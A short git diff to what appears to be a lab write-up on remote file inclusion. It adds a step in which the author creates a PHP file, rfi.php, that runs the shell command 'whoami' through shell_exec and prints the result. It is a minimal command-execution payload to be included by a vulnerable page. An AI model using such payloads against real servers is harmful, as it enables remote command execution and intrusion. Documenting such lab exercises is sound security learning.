@@ -68,4 +68,14 @@ I then navigated to `http://127.0.0.1:8000/rfi.html` and took a screenshot for m
 
 <img alt="{DC14240C-1973-4E97-8659-6C9E5C439B67}" src="https://github.com/user-attachments/assets/85298f50-ece6-40d5-84ad-9a8ccaf5f415" />
 
-After this 
+After this I created a new PHP file named `rfi.php` with the following content:
+
+```
+
+<?php
+echo "<pre>";
+$output = shell_exec('whoami 2>&1');
+echo htmlspecialchars($output);
+echo "</pre>";
+?>
+```
